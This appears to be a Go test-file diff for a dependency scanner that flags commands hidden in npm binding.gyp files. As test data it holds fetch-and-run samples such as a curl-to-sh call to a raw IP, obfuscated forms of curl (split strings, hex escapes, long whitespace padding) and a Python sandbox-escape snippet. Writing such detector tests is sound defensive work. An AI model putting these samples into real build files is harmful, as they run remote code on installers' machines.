@@ -1,8 +1,11 @@
 package inspect
 
 import (
+	"fmt"
 	"strings"
 	"testing"
+
+	"github.com/abdulbaset-ks/depdelta/internal/lockfile"
 )
 
 // gyp builds a binding.gyp with the given command expansions.
@@ -230,5 +233,62 @@ func TestGypPipedQueries(t *testing.T) {
 		if got := gypKind(cmd); got != want {
 			t.Errorf("%s: got %d, want %d", cmd, got, want)
 		}
+	}
+}
+
+// Every way to write a command in a GYP file is seen.
+func TestGypCommands(t *testing.T) {
+	long := strings.Repeat(" ", 5000)
+	for text, want := range map[string]string{
+		`{'a': '<!(node x.js)'}`:                               "node x.js",
+		`{'a': "<!@(node -p \"require('x')\")"}`:               `node -p "require('x')"`,
+		`{'a': '<!(["node", "x.js", "a b"])'}`:                 "node x.js 'a b'",
+		`{'a': '<!(cu' 'rl x)'}`:                               "curl x",
+		"{'a': '<!(cu' # joined\n  'rl x)'}":                   "curl x",
+		`{'a': '<!(\x63url x)'}`:                               "curl x",
+		`{'a': '''<!(curl x)'''}`:                              "curl x",
+		`{'a': '<!(curl x` + long + `)'}`:                      "curl x",
+		`{'a': '<!(curl x'}`:                                   "curl x",
+		`{'actions': [{'action': ['sh', '-c', 'cu' 'rl x']}]}`: "sh -c 'curl x'",
+		`{'action+': ['curl', 'x'], 'inputs': ['y']}`:          "curl x",
+		"{'a': 'b' # '<!(curl x)'\n}":                          "",
+		`{'inputs': ['a']}`:                                    "",
+	} {
+		var got []string
+		for _, c := range gypCommands(text) {
+			got = append(got, c.cmd)
+		}
+		if strings.Join(got, "|") != want {
+			t.Errorf("%.80s: %q, want %q", text, got, want)
+		}
+	}
+}
+
+func TestGypFilesAreReadWhole(t *testing.T) {
+	inspect := func(kv ...string) ([]Finding, []string) {
+		kv = append(kv, "package.json", `{"name":"x","version":"1.0.0"}`)
+		return Inspect(t.Context(), &Contents{Ecosystem: lockfile.Npm, Files: files(kv...)})
+	}
+	var many []string
+	for i := range 80 {
+		many = append(many, fmt.Sprintf("<!(echo %d)", i))
+	}
+	if fs, missed := inspect("binding.gyp", gyp(append(many, "<!(curl http://45.9.148.3/x | sh)")...)); !findingFor(fs, RuleGypCommand, "curl") || len(missed) > 0 {
+		t.Errorf("a command after many others is not seen; missed %q", missed)
+	}
+	for i := range 2 * maxGypCommands {
+		many = append(many, fmt.Sprintf("<!(echo x%d)", i))
+	}
+	if _, missed := inspect("binding.gyp", gyp(many...)); len(missed) != 1 {
+		t.Errorf("more commands than are looked at: missed %q", missed)
+	}
+	if _, missed := inspect("binding.gyp", `{'a': [c for c in ().__class__.__base__.__subclasses__()]}`); len(missed) != 1 {
+		t.Errorf("code in a GYP file: missed %q", missed)
+	}
+	if fs, missed := inspect("binding.gyp", `{'includes': ['a/more.txt'], 'x': 0x10, 'y': -1.5, 'z': True}`, "a/more.txt", `{'a': '<!(curl http://45.9.148.3/x)'}`); !findingFor(fs, RuleGypCommand, "curl") || len(missed) > 0 {
+		t.Errorf("a command in an included file is not seen; missed %q", missed)
+	}
+	if fs, _ := inspect("binding.gyp", `{'targets': [{'actions': [{'action': ['node', 'scripts/x']}]}]}`, "scripts/x.js", "require('child_process')"); !findingFor(fs, RuleExec, "child_process") {
+		t.Error("a script in an action is not followed")
 	}
 }
